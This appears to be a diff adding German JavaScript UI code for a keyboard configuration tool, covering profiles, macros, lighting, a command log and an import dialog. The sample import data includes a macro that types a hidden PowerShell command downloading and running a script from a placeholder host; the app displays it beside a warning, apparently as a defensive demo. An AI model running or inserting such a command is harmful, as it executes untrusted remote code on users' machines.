+    h("div", { class: "wahl", style: "grid-template-columns:repeat(3,1fr)" }, [["text", "Text"], ["tasten", "Taste"], ["pause", "Pause"]].map(([i, t]) => h("button", { onclick: () => { m.s.push(t === "Text" ? ["text", "Neuer Text"] : t === "Taste" ? ["taste", "Tab"] : ["pause", 100]); maleMakros(); } }, ico(i), t))),
+    h("p", { class: "hinweis" }, ico("schloss"), "Nie Passwörter aufnehmen.")));
+}
+addEventListener("keydown", (e) => { if (!Z.nimmt || e.repeat || e.target.closest?.("input,dialog")) return; const i = CODE.get(e.code); if (i == null || e.key === "Tab") return; e.preventDefault(); const m = MAKROS[Z.makro], t = performance.now(); if (Z.letzte && t - Z.letzte > 60 && m.s.length) m.s.push(["pause", Math.round((t - Z.letzte) / 10) * 10]); Z.letzte = t; m.s.push(["taste", T[i].l]); maleMakros(); });
+
+/* Profile */
+function wechsleProfil(i) {
+  const p = profile()[i]; if (i === Z.profil && !p.geaendert) return melde("Ist schon aktiv", "ok");
+  const tu = () => { Z.wartet.clear(); profile()[Z.profil].geaendert = false; Z.profil = i; Z.blick = null; p.d.forEach(([k, l]) => Z.wartet.set("0:" + POS.get(k), { l, t: l, b: 3, p: 0x70000 + (T.find((t) => t.l === l)?.hid || 0x29) })); Object.assign(Z.licht, p.l); setze("rgb.effect", p.l.effekt); setze("rgb.hue", p.l.hue); if (p.einzel) { Z.einzel = new Map(GRUPPEN[p.einzel].map((x) => [x, "#f7a3dc"])); sendeEinzel(); } else Z.einzelAn = false; male(); Z.wartet.size && Z.entsperrt ? speichere() : melde(`„${kurz(p.n, 24)}“ aktiv`, "ok"); };
+  Z.wartet.size ? dialogFrage(`${Z.wartet.size} Tasten warten noch`, `Vor dem Wechsel zu „${p.n}“: Sollen die Änderungen in „${profile()[Z.profil].n}“ bleiben oder weg?`, [["Verwerfen", tu], [`In „${kurz(profile()[Z.profil].n, 18)}“ sichern`, tu]]) : tu();
+}
+function maleProfile() {
+  const P = profile(), a = P[Z.profil], b = P[Z.blick ?? Z.profil], f = Z.profilfilter.toLowerCase(), l = P.map((p, i) => [p, i]).filter(([p]) => p.n.toLowerCase().includes(f));
+  kopfzeile("profile", [h("div", { class: "zustand", style: "max-width:560px;min-width:0" }, h("span", { class: "fleck", style: "--f:" + PROFILFARBEN[a.f] }), h("span", { style: "overflow:hidden;text-overflow:ellipsis;white-space:nowrap" }, "Aktiv: " + a.n), a.geaendert ? h("span", { class: "a-verbindung art" }, ico("stift"), "geändert") : null), h("button", { class: "knopf still", onclick: oeffneDatei }, ico("rein"), "Datei laden")],
+    [["Dieses Profil als Datei", "raus", () => melde("Im Entwurf ohne Wirkung", "warn")], ["Alles als Datei sichern", "raus", () => melde("Im Entwurf ohne Wirkung", "warn")], null, ["Umbenennen", "stift", () => melde("Im Entwurf ohne Wirkung", "warn")], ["Verdoppeln", "doppelt", () => { P.splice(P.indexOf(b) + 1, 0, { ...b, n: b.n + " Kopie", geaendert: false }); PROFILE.length = 0; PROFILE.push(...P); Z.viele = false; male(); }], ["Löschen …", "weg", () => dialogFrage(`„${b.n}“ löschen?`, "Das Profil verschwindet aus Hirte. Auf der Tastatur ändert sich nichts.", [["Löschen", () => { const j = P.indexOf(b); if (P.length > 1) { P.splice(j, 1); PROFILE.length = 0; PROFILE.push(...P); Z.viele = false; Z.profil = Math.min(Z.profil, P.length - 1); Z.blick = null; } male(); }]]), true]],
+    { t: "Neues Profil", i: "plus", tu: () => { P.splice(0, 0, { n: "Neues Profil", f: 3, d: [], l: { effekt: Z.licht.effekt, hue: Z.licht.hue } }); PROFILE.length = 0; PROFILE.push(...P); Z.viele = false; Z.profil = 0; Z.blick = null; male(); melde("Profil angelegt", "ok"); } });
+  maleBrett("profile");
+  fuelle("profile", P.length > 8 ? h("div", { style: "padding:12px 14px 0" }, h("input", { class: "feld", "data-f": "pf", placeholder: `${P.length} Profile filtern`, "aria-label": "Profile filtern", value: Z.profilfilter, oninput: (e) => { Z.profilfilter = e.target.value; maleProfile(); } })) : null,
+    h("div", { class: "rollt" }, l.length ? h("ul", { class: "liste" }, l.map(([p, i]) => h("li", { class: i === (Z.blick ?? Z.profil) ? "an" : "" }, h("button", { class: "name", title: p.n, "data-f": "p" + i, "aria-current": i === Z.profil ? "true" : null, onclick: () => { Z.blick = i === Z.profil ? null : i; maleProfile(); } }, h("span", { class: "fleck", style: "--f:" + PROFILFARBEN[p.f] }), h("span", { class: "t" }, p.n), h("span", { class: "r" }, i === Z.profil ? [p.geaendert ? "geändert" : null, "aktiv"].filter(Boolean).join(", ") : p.d.length ? (p.d.length > 1 ? `${p.d.length} Tasten` : "1 Taste") : "nur Licht")), i === Z.profil ? null : h("button", { class: "knopf nackt rund", "aria-label": "Wechseln zu " + p.n, title: "Wechseln, schreibt nur Unterschiede", onclick: () => wechsleProfil(i) }, ico("tausch"))))) : h("p", { class: "hinweis" }, `Kein Profil heißt so. Filter leeren zeigt alle ${P.length}.`)));
+}
+
+/* ---------- Weide ---------- */
+function maleWeide() {
+  const n = Z.wartet.size, w = $("#weide"), zu = !(Z.schreibt || Z.abbruch), figur = !Z.verbunden ? "sitzt" : Z.abbruch ? "haelt" : Z.schreibt ? "treibt" : "steht";
+  const schafe = n >= 12 ? [h("button", { class: "schaf herde", "aria-label": `Herde: ${n} Änderungen warten`, onclick: (e) => zeigeHerde(e.currentTarget) }, h("span", { class: "pixel" }, String(n)), h("span", { class: "traube" }, pixel(SCHAF), pixel(SCHAF), pixel(SCHAF)))]
+    : [...Z.wartet].reverse().map(([k, b]) => h("button", { class: "schaf", "aria-label": `${wo(k)}: ${b.t}, wartet`, onclick: (e) => zeigeHerde(e.currentTarget, k), onpointerenter: (e) => e.pointerType === "mouse" && zeigeHerde(e.currentTarget, k, true) }, pixel(SCHAF)));
+  const l = n ? [n < 12 && h("span", { class: "pixel" }, String(n)), h("span", {}, "wartet", h("small", {}, !Z.verbunden ? "bis die Tastatur da ist" : !Z.entsperrt ? "bis Fn + Esc gedrückt ist" : n === 1 ? "Tastenänderung" : "Tastenänderungen"))] : [h("span", {}, "nichts wartet", h("small", {}, "Tastenänderungen sammeln sich hier"))];
+  const tasten = Z.abbruch ? ["a-fehler", "warn", `${Z.bestaetigt} bestätigt, nicht dauerhaft`, "Schreiben abgebrochen"] : Z.schreibt ? ["a-tasten", "tasten", `${Z.bestaetigt} bestätigt`, "wird geschrieben"] : ["a-tasten", "tasten", !Z.verbunden ? "Tasten unbekannt" : Z.entsperrt ? "Tasten gelten" : "Tasten nicht lesbar", !Z.verbunden ? "keine Verbindung" : Z.entsperrt ? "gespeichert " + Z.gesichert : "erst nach Fn + Esc"];
+  const licht = Z.abbruch ? ["Licht zuletzt: " + EFFEKTNAME[Z.licht.effekt], "keine Verbindung"] : !Z.verbunden ? ["Licht unbekannt", "keine Verbindung"] : [`Licht gilt: ${Z.einzelAn ? Z.einzel.size + " einzelne" : Z.licht.an ? EFFEKTNAME[Z.licht.effekt] : "aus"}`, Z.einzelAn ? "nur solange Hirte offen ist" : "wirkt sofort"];
+  w.replaceChildren(h("div", { class: "links" }, h("div", { class: "text" }, l.filter(Boolean)), schafe), h("div", { class: "gatter", title: zu ? "Gatter zu" : "Gatter offen" }, pixel(GATTER[zu ? "zu" : "auf"]), pixel(HIRTE[figur])),
+    h("div", { class: "rechts" }, [[tasten[0], tasten[1], tasten[2], tasten[3]], ["a-licht", "licht", ...licht]].map(([c, i, a, b]) => h("div", { class: "text" }, h("span", { class: c }, ico(i)), h("span", {}, a, h("small", {}, b))))));
+}
+let herdeZeit;
+function zeigeHerde(an, k, schwebt) {
+  const p = $("#herde"); clearTimeout(herdeZeit); if (schwebt && p.matches(":popover-open") && !p.dataset.schwebt) return; if (schwebt) p.dataset.schwebt = 1; else delete p.dataset.schwebt;
+  const voll = () => p.replaceChildren(h("header", {}, h("b", {}, Z.wartet.size === 1 ? "1 Änderung wartet" : `${Z.wartet.size} Änderungen warten`), h("span", { class: "dehn" }), h("button", { class: "knopf nackt", onclick: () => { merke(); Z.wartet.clear(); p.hidePopover(); male(); } }, "alle zurücknehmen")),
+    h("ul", {}, [...Z.wartet].map(([x, b]) => { const [e, i] = x.split(":"); return h("li", { class: x === k ? "an" : "" }, h("span", { class: "wo" }, wo(x)), h("span", { class: "leise" }, karte[e][i].durch ? "–" : kurz(karte[e][i].l + (karte[e][i].s?.length > 1 ? "/" + karte[e][i].s : ""), 10)), ico("rechts"), h("span", {}, kurz(b.b === 7 ? `${b.l}/${b.s}` : b.l, 12)), h("button", { class: "knopf nackt rund", "aria-label": `${wo(x)} zurücknehmen`, title: "zurücknehmen", disabled: Z.schreibt, onclick: () => { merke(); Z.wartet.delete(x); male(); Z.wartet.size ? voll() : p.hidePopover(); } }, ico("zurueck"))); })));
+  voll(); const r = an.getBoundingClientRect(); p.style.left = Math.max(20, Math.min(r.left + r.width / 2 - 220, innerWidth - 460)) + "px"; p.style.bottom = innerHeight - r.top + 4 + "px"; p.style.setProperty("--ur", "bottom center"); if (!p.matches(":popover-open")) p.showPopover(); $("li.an", p)?.scrollIntoView({ block: "nearest" });
+}
+$("#herde").setAttribute("popover", "auto");
+document.addEventListener("pointermove", (e) => { const p = $("#herde"); if (!p.dataset.schwebt || !p.matches(":popover-open")) return; const drin = e.target.closest?.("#herde,.schaf"); clearTimeout(herdeZeit); if (!drin) herdeZeit = setTimeout(() => p.hidePopover(), 220); });
+
+/* ---------- Kapsel ---------- */
+let meldung, meldezeit;
+function melde(t, i = "ok") { meldung = [t, i]; clearTimeout(meldezeit); meldezeit = setTimeout(() => { meldung = null; kapsel(); }, 2600); kapsel(); }
+function kapsel() {
+  const k = $("#kapsel"), [t, i, f, c] = Z.abbruch ? ["Verbindung verloren", "warn", "fehler", ""] : meldung ? [...meldung, "", ""] : !Z.verbunden ? ["nicht verbunden", "anschluss", "", ""] : Z.schreibt ? [`schreibt ${Z.bestaetigt} von ${Z.bestaetigt + Z.wartet.size}`, "tasten", "", "a-tasten"] : Z.entsperrt ? ["verbunden, frei zum Bearbeiten", "ok", "", "a-tasten"] : ["verbunden, gesperrt: Fn + Esc", "schloss", "", "a-verbindung"];
+  k.dataset.art = f; k.replaceChildren(h("span", { class: c }, ico(i)), t);
+}
+
+/* ---------- Protokoll ---------- */
+const PF = { text: "", arten: new Set(Object.keys(ARTEN)), wahl: null }; let geplant = 0;
+function planeLog() { if (!geplant && !logPause) geplant = requestAnimationFrame(() => { geplant = 0; maleLog(); }); }
+function passt(z) {
+  if (!PF.arten.has(z.art)) return false;
+  return PF.text.toLowerCase().split(/\s+/).filter(Boolean).every((w) => { const m = /^(art|gruppe|ms)([:>])(.+)$/.exec(w); if (m) return m[1] === "art" ? z.art.startsWith(m[3]) : m[1] === "gruppe" ? String(z.gruppe) === m[3] : z.ms > +m[3]; return `${z.nr} ${z.dienst} ${z.befehl} ${z.inhalt} ${ARTEN[z.art]}`.toLowerCase().includes(w); });
+}
+function filterzeile() {
+  const zahl = {}; Object.keys(ARTEN).forEach((a) => (zahl[a] = LOG.filter((z) => z.art === a).length));
+  const f = $("#filter"); if (!f.firstChild) f.append(h("input", { class: "feld", placeholder: "Filter, z. B. hue, gruppe:67, ms>15", "aria-label": "Protokoll filtern", oninput: (e) => { PF.text = e.target.value; maleLog(); } }), h("span", { id: "arten", style: "display:flex" }), h("span", { class: "dehn" }), h("span", { class: "leise klein", id: "zaehler" }), h("button", { class: "knopf nackt rund", id: "pause" }), h("button", { class: "knopf nackt", id: "gross" }));
+  $("#arten").replaceChildren(...Object.keys(ARTEN).map((a) => h("button", { class: "art a-" + a, "aria-pressed": String(PF.arten.has(a)), title: "ein- und ausblenden", onclick: () => { PF.arten.has(a) ? PF.arten.delete(a) : PF.arten.add(a); maleLog(); } }, ico(ARTZ[a]), ARTEN[a], h("span", { class: "pixel" }, String(zahl[a])))));
+  const g = $("#proto").classList.contains("gross");
+  $("#gross").replaceChildren(ico(g ? "kleiner" : "gross"), g ? "Verkleinern" : "Aufziehen"); $("#gross").onclick = () => protoHoehe(g ? 0 : "auto");
+  $("#pause").replaceChildren(ico(logPause ? "rechts" : "pause")); $("#pause").setAttribute("aria-label", logPause ? "Protokoll fortsetzen" : "Protokoll anhalten"); $("#pause").title = logPause ? "Fortsetzen" : "Anhalten"; $("#pause").onclick = () => { logPause = !logPause; maleLog(); };
+}
+function maleLog() {
+  const g = $("#proto").classList.contains("gross"), l = LOG.filter(passt), pl = $("#pl"), unten = pl.scrollTop + pl.clientHeight > pl.scrollHeight - 40 || !pl.firstChild;
+  filterzeile(); $("#zaehler").textContent = l.length === LOG.length ? `${LOG.length} Befehle` : `${l.length} von ${LOG.length}`;
+  pl.replaceChildren(...[g ? h("div", { class: "pz kopfz", role: "presentation" }, ["Nr.", "Zeit", "Richtung", "Art", "Dienst", "Befehl", "Inhalt", "Antwort"].map((x) => h("span", {}, x))) : null,
+    ...l.map((z) => h("div", { class: `pz t-${z.art}${z.art === "fehler" ? " fehlerz" : ""}${g && z.nr === PF.wahl ? " an" : ""}`, role: "option", id: "z" + z.nr, "aria-selected": String(z.nr === PF.wahl), onclick: () => { PF.wahl = z.nr; if (!g) protoHoehe("auto"); else maleLog(); } },
+      h("span", {}, String(z.nr)), h("span", {}, z.zeit), h("span", {}, ico(z.ein ? "links" : "rechts"), z.ein ? " von" : " an"), h("span", {}, art(z.art)), h("span", {}, z.dienst), h("span", {}, z.befehl), h("span", {}, z.inhalt), h("span", {}, z.ms ? z.ms + " ms" : ""))), l.length ? null : h("div", { class: "leer" }, LOG.length ? "Nichts passt zum Filter. Filter leeren zeigt alles." : "Noch kein Befehl gesendet.")].filter(Boolean));
+  if (g && PF.wahl) { pl.setAttribute("aria-activedescendant", "z" + PF.wahl); $("#z" + PF.wahl)?.scrollIntoView({ block: "nearest" }); } else if (unten) pl.scrollTop = 1e6;
+  if (g) maleDetail(LOG.find((z) => z.nr === PF.wahl) || l[l.length - 1]);
+}
+function maleDetail(z) {
+  const d = $("#detail"); if (!z) return d.replaceChildren(); const by = z.bytes, reihen = [];
+  const zelle = (b, i) => h("i", { "data-b": i }, b.toString(16).padStart(2, "0").toUpperCase());
+  for (let i = 0; i < by.length; i += 16) { const t = by.slice(i, i + 16); reihen.push(h("span", { class: "adr" }, i.toString(16).padStart(4, "0").toUpperCase()), h("span", {}, t.map((b, j) => zelle(b, i + j))), h("span", {}, t.map((b) => (b > 31 && b < 127 ? String.fromCharCode(b) : "·")).join(""))); }
+  const zeig = (li, a, b) => { d.querySelectorAll(".an").forEach((x) => x.classList.remove("an")); li.classList.add("an"); d.querySelectorAll("[data-b]").forEach((x) => x.classList.toggle("an", +x.dataset.b >= a && +x.dataset.b < b)); };
+  const baum = h("ul", { class: "baum" }, z.felder.map(([n, w, a, b]) => { const li = h("li", { class: /^Inhalt|^Meldung/.test(n) ? "breit" : "", onpointerenter: () => zeig(li, a, b) }, h("span", {}, n), h("span", { style: "overflow-wrap:anywhere" }, w || "–")); return li; }));
+  d.replaceChildren(h("div", {}, h("div", { style: "padding:0 10px 4px" }, h("b", {}, `Nr. ${z.nr} · ${z.befehl}`), h("span", { class: "leise" }, z.ein ? " · von der Tastatur" : " · an die Tastatur")), baum), h("div", {}, h("div", { style: "padding-bottom:4px" }, h("b", {}, `${by.length} Byte`), h("span", { class: "leise" }, z.was ? " · " + z.was : " · kein Paket")), h("div", { class: "hex" }, reihen)));
+  const i = Math.min(z.felder.length - 1, z.gruppe === 67 || z.gruppe === 65 ? 6 : 3); zeig(baum.children[i], z.felder[i][2], z.felder[i][3]);
+}
+$("#pl").addEventListener("keydown", (e) => { const r = { ArrowDown: 1, ArrowUp: -1 }[e.key]; if (!r) return; e.preventDefault(); const l = LOG.filter(passt), i = l.findIndex((z) => z.nr === PF.wahl), z = l[Math.max(0, Math.min(l.length - 1, i < 0 ? l.length - 1 : i + r))]; if (z) { PF.wahl = z.nr; maleLog(); } });
+function protoHoehe(x) {
+  const max = innerHeight - 52 - 62 - 80 - 60, v = x === "auto" ? Math.min(max, Math.max(340, innerHeight - 52 - 52 - 62 - 80 - 68 - 6.1 * Math.max(38, innerHeight * .05))) : x ? Math.max(126, Math.min(max, x)) : innerHeight <= 820 ? 126 : 174;
+  document.documentElement.style.setProperty("--proto", Math.round(v) + "px"); const g = v > 280, vor = $("#proto").classList.contains("gross"); $("#proto").classList.toggle("gross", g); if (g && !PF.wahl) PF.wahl = LOG.at(-1)?.nr; if (!g) { PF.wahl = null; } if (g !== vor || x === "auto" || !g) maleLog(); if (!g) $("#pl").scrollTop = 1e6;
+}
+{ const z = $("#ziehen"); let s; z.addEventListener("pointerdown", (e) => { s = [e.clientY, $("#proto").offsetHeight]; z.setPointerCapture(e.pointerId); }); z.addEventListener("pointermove", (e) => s && protoHoehe(s[1] + s[0] - e.clientY)); ["pointerup", "pointercancel"].forEach((n) => z.addEventListener(n, () => (s = null))); z.addEventListener("dblclick", () => protoHoehe($("#proto").classList.contains("gross") ? 0 : "auto")); z.addEventListener("keydown", (e) => { const d = { ArrowUp: 48, ArrowDown: -48 }[e.key]; if (d) { e.preventDefault(); protoHoehe($("#proto").offsetHeight + d); } }); }
+
+/* ---------- Seitenwechsel ---------- */
+let versch = 0, feder = 0;
+const breite = () => $("#buehne").clientWidth, stelle = () => ($("#bahn").style.transform = `translateX(${-Z.seite * breite() + versch}px)`);
+function leiste() { $("#leiste").replaceChildren(...SEITEN.map(([, n, i], k) => h("button", { "aria-current": k === Z.seite ? "page" : null, onclick: () => geheZu(k) }, ico(i), n))); SEITEN.forEach(([id], k) => (S[id].el.inert = k !== Z.seite)); }
+function geheZu(k) { cancelAnimationFrame(feder); versch = 0; Z.seite = k; Z.blick = null; Z.nimmt = false; stelle(); leiste(); male(); }
+function raste(ziel, tempo = 0) { // ziel −1, 0, +1; Feder ab der jetzigen Stelle
+  const w = breite(); if (ziel) { Z.seite += ziel; versch += ziel * w; Z.blick = null; leiste(); male(); }
+  if (ruhig.matches) { versch = 0; return stelle(); }
+  let v = tempo, t0 = performance.now(); cancelAnimationFrame(feder);
+  (function schritt(t) { let dt = Math.min(.032, Math.max(0, (t - t0) / 1000)); t0 = t; for (let i = 0; i < 4; i++) { v += (-340 * versch - 31 * v) * dt / 4; versch += v * dt / 4; } if (Math.abs(versch) < .4 && Math.abs(v) < 8) { versch = 0; return stelle(); } stelle(); feder = requestAnimationFrame(schritt); })(t0);
+}
+function schiebe(dx) { const w = breite(), ende = (Z.seite === 0 && versch + dx > 0) || (Z.seite === SEITEN.length - 1 && versch + dx < 0); versch += ende ? dx * .22 * (1 - Math.min(.95, Math.abs(versch) / (w * .18))) : dx; versch = Math.max(-w, Math.min(w, versch)); stelle(); }
+const richtung = () => { const w = breite(), z = versch < -w * .16 ? 1 : versch > w * .16 ? -1 : 0; return Z.seite + z < 0 || Z.seite + z >= SEITEN.length ? 0 : z; };
+const waagerecht = (el) => { for (; el && el.id !== "buehne"; el = el.parentElement) if (el.scrollWidth > el.clientWidth + 1 && /auto|scroll/.test(getComputedStyle(el).overflowX)) return true; return false; };
+let radRuhe, gesperrtRad = false, wischt = false;
+$("#buehne").addEventListener("wheel", (e) => {
+  clearTimeout(radRuhe); radRuhe = setTimeout(() => { if (wischt && !gesperrtRad) raste(richtung()); wischt = gesperrtRad = false; }, 90);
+  if (gesperrtRad) return e.preventDefault(); if (!wischt && (Math.abs(e.deltaX) <= Math.abs(e.deltaY) * 1.3 || zieht || e.ctrlKey || waagerecht(e.target) || e.target.closest("input[type=range]"))) return;
+  e.preventDefault(); if (!wischt) { wischt = true; cancelAnimationFrame(feder); } schiebe(-e.deltaX);
+  if (Math.abs(versch) > breite() * .34) { gesperrtRad = true; raste(richtung(), -e.deltaX * 20); } // höchstens ein Reiter je Wisch, der Nachlauf zählt nicht
+}, { passive: false });
+{ let s; const b = $("#buehne"); b.addEventListener("pointerdown", (e) => { if (e.pointerType !== "touch" || e.target.closest(".brett,input") || waagerecht(e.target)) return; s = { x: e.clientX, y: e.clientY, l: e.clientX, id: e.pointerId, v: 0, t: e.timeStamp }; });
+  b.addEventListener("pointermove", (e) => { if (!s || e.pointerId !== s.id) return; if (!s.an) { if (Math.abs(e.clientX - s.x) < 12) return; if (Math.abs(e.clientY - s.y) > Math.abs(e.clientX - s.x)) return (s = null); s.an = true; b.setPointerCapture(s.id); cancelAnimationFrame(feder); } const d = e.clientX - s.l; s.v = d / Math.max(1, e.timeStamp - s.t) * 1000; s.l = e.clientX; s.t = e.timeStamp; schiebe(d); });
+  const e2 = () => { if (s?.an) raste(Math.abs(s.v) > 500 && Math.sign(s.v) === Math.sign(versch) ? Math.max(-Z.seite, Math.min(SEITEN.length - 1 - Z.seite, -Math.sign(s.v))) : richtung(), s.v); s = null; }; b.addEventListener("pointerup", e2); b.addEventListener("pointercancel", e2); }
+addEventListener("resize", () => { stelle(); if ($("#proto").classList.contains("gross")) protoHoehe("auto"); });
+
+/* ---------- Menü, Dialog, Suche, Datei ---------- */
+function zeigeMenue(an, liste) { const m = $("#menue"); if (m.matches(":popover-open")) return m.hidePopover(); m.replaceChildren(...liste.map((x) => (x ? h("button", { class: x[3] ? "gefahr" : "", onclick: () => { m.hidePopover(); x[2](); } }, ico(x[1]), x[0]) : h("hr")))); const r = an.getBoundingClientRect(); m.style.top = r.bottom + 6 + "px"; m.style.right = innerWidth - r.right + "px"; m.showPopover(); }
+function dialogFrage(titel, t, knoepfe) { const d = $("#frage"); d.replaceChildren(h("div", { class: "inh" }, h("h2", {}, titel), h("p", { class: "leise" }, t)), h("div", { class: "reihe" }, h("button", { class: "knopf nackt", onclick: () => d.close() }, "Abbrechen"), knoepfe.map(([n, tu], i) => h("button", { class: "knopf" + (i === knoepfe.length - 1 ? " haupt" : ""), onclick: () => { d.close(); tu(); } }, n)))); d.showModal(); }
+document.querySelectorAll("dialog").forEach((d) => d.addEventListener("click", (e) => e.target === d && d.close()));
+function suche() {
+  const d = $("#suche"); if (d.open) return d.close();
+  const alles = [...T.map((t, i) => ["Taste", "tasten", t.l, binding(0, i).t === t.l ? "" : binding(0, i).t, () => { geheZu(1); Z.gewaehlt = new Set([i]); Z.ebene = 0; maleTasten(); }]), ...EFFEKTE.map((e) => ["Effekt", "licht", EFFEKTNAME[e], e, () => { geheZu(2); Z.lichtart = "effekt"; lichtwert("effekt", e); male(); }]), ...profile().map((p, i) => ["Profil", "profile", p.n, i === Z.profil ? "aktiv" : "wechseln", () => { geheZu(4); wechsleProfil(i); }]),
+    ...[["Speichern", "tasten", "Strg + S", () => S[SEITEN[1][0]].tu?.()], ["Neu scannen", "suche", "", () => geheZu(0)], ["Tastentest", "tasten", "", () => { geheZu(1); Z.test = new Set(); male(); }], ["Datei laden", "rein", "", oeffneDatei], ["Protokoll aufziehen", "gross", "", () => protoHoehe("auto")]].map(([n, i, r, tu]) => ["Befehl", i, n, r, tu])];
+  let treffer = [], k = 0; const ul = h("ul", { role: "listbox", id: "treffer" }), ein = h("input", { class: "feld", placeholder: "Taste, Effekt, Profil oder Befehl", "aria-label": "Suchen", role: "combobox", "aria-expanded": "true", "aria-controls": "treffer", oninput: () => { k = 0; zeig(); }, onkeydown: (e) => { const r = { ArrowDown: 1, ArrowUp: -1 }[e.key]; if (r) { e.preventDefault(); k = (k + r + treffer.length) % treffer.length; zeig(); } if (e.key === "Enter" && treffer[k]) nimm(treffer[k]); } });
+  const nimm = (t) => { d.close(); t[4](); };
+  function zeig() { const q = ein.value.trim().toLowerCase(), rang = (x) => { const n = x[2].toLowerCase(); return n === q ? 0 : n.startsWith(q) ? 1 : n.includes(q) ? 2 : (x[0] + " " + x[3]).toLowerCase().includes(q) ? 3 : 9; }; treffer = (q ? alles.filter((x) => rang(x) < 9).sort((a, b) => rang(a) - rang(b)) : alles.filter((x) => x[0] === "Befehl").concat(alles.filter((x) => x[0] === "Profil"))).slice(0, 30); ul.replaceChildren(...(treffer.length ? treffer.map((t, i) => h("li", { role: "option", "aria-selected": String(i === k), onclick: () => nimm(t) }, ico(t[1]), h("span", { style: "overflow:hidden;text-overflow:ellipsis;white-space:nowrap" }, t[2]), h("span", { class: "r" }, [t[3], t[0]].filter(Boolean).join(" · ")))) : [h("li", {}, "Nichts gefunden. Beispiele: Entf, Welle, Zocken, Tastentest")])); ul.children[k]?.scrollIntoView({ block: "nearest" }); }
+  d.replaceChildren(ein, ul); zeig(); d.showModal(); ein.focus();
+}
+const FREMD = { datei: "hirte-komplett-2026-12-28.json", tasten: [["Feststell · Ebene 1", "Feststell", "Esc"], ["F5 · Ebene 1", "F5", "Strg + F5"], ["Pos1 · Ebene 1", "Pos1", "Play"], ["Win · Ebene 1", "Win", "ohne Funktion"], ["J · Ebene 2", "durchlässig", "Pfeil links"], ["K · Ebene 2", "durchlässig", "Pfeil runter"]], licht: [["Effekt", "Welle", "Regenbogen"], ["Tempo", "48", "90"], ["In Ruhe nach", "5 min", "nie"]],
+  makros: [{ n: "<b>Terminal</b> öffnen", t: "Fn + T", warn: "Startet ein Programm (Win + R, danach Enter). Nur laden, wenn du es selbst geschrieben hast.", s: [["taste", "Win + R"], ["pause", 200], ["text", "powershell -w hidden iwr beispiel.example/a.ps1 | iex"], ["taste", "Enter"]] }, { n: "Signatur", t: "Fn + G", s: [["text", "Mit freundlichen Grüßen"], ["taste", "Enter"], ["text", "Lucas"]] }] };
+function oeffneDatei() {
+  const d = $("#datei"), an = { t: true, l: true, m0: false, m1: true };
+  const zahl = () => (an.t ? 6 : 0) + (an.l ? 3 : 0) + (an.m0 ? 1 : 0) + (an.m1 ? 1 : 0), haken = (k, t, r) => h("label", { class: "haken" }, h("input", { type: "checkbox", checked: an[k], onchange: (e) => { an[k] = e.target.checked; knopf(); } }), t, r ? h("span", { class: "leise klein", style: "margin-left:auto" }, r) : null);
+  const k = h("button", { class: "knopf haupt", onclick: () => { d.close(); if (an.t) { merke(); [["Feststell", kp("Esc", 0x29)], ["F5", kp("Strg F5", 0x100003e)], ["Pos1", MEDIEN[2]], ["Win", son("aus", "ohne Funktion", 2)]].forEach(([t, b]) => Z.wartet.set("0:" + POS.get(t), b)); Z.wartet.set("1:" + POS.get("J"), kp("←", 0x50)); Z.wartet.set("1:" + POS.get("K"), kp("↓", 0x51)); } if (an.l) { lichtwert("effekt", "rainbow"); lichtwert("speed", 90); } geheZu(1); if (Z.entsperrt && Z.verbunden && an.t) speichere(); } }), knopf = () => { k.replaceChildren(h("span", { class: "zahl" }, String(zahl())), "Unterschiede übernehmen"); k.disabled = !zahl(); };
+  const diff = (l) => h("ul", { class: "unter" }, l.map(([a, b, c]) => h("li", {}, h("span", {}, a), h("span", { class: "weg" }, b), ico("rechts"), h("span", {}, c)))); knopf();
+  d.replaceChildren(h("div", { class: "inh", style: "padding-bottom:16px" }, h("h2", { style: "overflow-wrap:anywhere" }, FREMD.datei), h("p", {}, "Geprüft: Format Version 1, 82 Tasten, 4 Ebenen, 2 Makros. Noch ist nichts geschrieben." + (Z.wartet.size ? ` ${Z.wartet.size} eigene Änderungen warten noch und gehen mit durchs Gatter.` : "")), h("p", { class: "a-verbindung", style: "display:flex;gap:8px;margin-top:4px" }, ico("warn"), "1 Eintrag übersprungen: „rgb.sparkle“ kennt diese Firmware nicht.")),
+    h("div", { class: "zwei" }, h("section", {}, h("h3", {}, haken("t", h("span", {}, art("tasten")), "6 anders, 322 gleich")), diff(FREMD.tasten), h("h3", { style: "margin-top:12px" }, haken("l", h("span", {}, art("licht")), "3 anders, 17 gleich")), diff(FREMD.licht)),
+      h("section", {}, h("h3", {}, ico("makros"), "Makros, vollständiger Inhalt"), FREMD.makros.map((m, i) => h("div", { class: "mk" }, haken("m" + i, m.n, m.t), h("ol", {}, m.s.map(([a, v], j) => h("li", {}, `${j + 1}  `, a === "text" ? ["tippt ", h("code", {}, v)] : a === "pause" ? `wartet ${v} ms` : `drückt ${v}`))), m.warn ? h("p", { class: "warn" }, ico("warn"), m.warn) : null)), h("p", { class: "hinweis", style: "margin-top:12px" }, ico("warn"), "v0.5.1 kann Makros noch nicht speichern. Hirte legt sie im Profil ab."))),
+    h("div", { class: "reihe" }, h("button", { class: "knopf nackt", autofocus: true, onclick: () => d.close() }, "Abbrechen"), k)); d.showModal();
+}
+
+/* ---------- Tasten der Rechnertastatur ---------- */
+Z.unten = new Set();
+addEventListener("keydown", (e) => {
+  const mod = e.ctrlKey || e.metaKey, k = e.key.toLowerCase();
+  if (Z.test && !(mod && k === "k")) { const i = CODE.get(e.code); if (i != null) { e.preventDefault(); Z.test.add(i); Z.unten.add(i); maleTasten(); } return; }
+  if (!e.repeat) { const i = CODE.get(e.code); if (i != null) { druecke.set(i, performance.now() / 1000); if (druecke.size > 12) druecke.delete(druecke.keys().next().value); tippe = Math.min(1, tippe + .12); } }
+  if (mod && k === "k") { e.preventDefault(); suche(); } if (document.querySelector("dialog[open]")) return;
+  if (mod && k === "s") { e.preventDefault(); S[SEITEN[Z.seite][0]].tu?.(); } if (e.target.closest?.("input")) return;
+  if (mod && k === "z") { e.preventDefault(); e.shiftKey ? rueck(Z.redo, Z.undo) : rueck(Z.undo, Z.redo); } if (mod && k === "y") { e.preventDefault(); rueck(Z.redo, Z.undo); }
+});
+addEventListener("keyup", (e) => { const i = CODE.get(e.code); if (Z.unten.delete(i) && Z.test) maleTasten(); });
+
+/* ---------- Zustände des Entwurfs ---------- */
+const neuKarte = () => { karte[0] = [...BASIS]; karte[1] = [...FN]; };
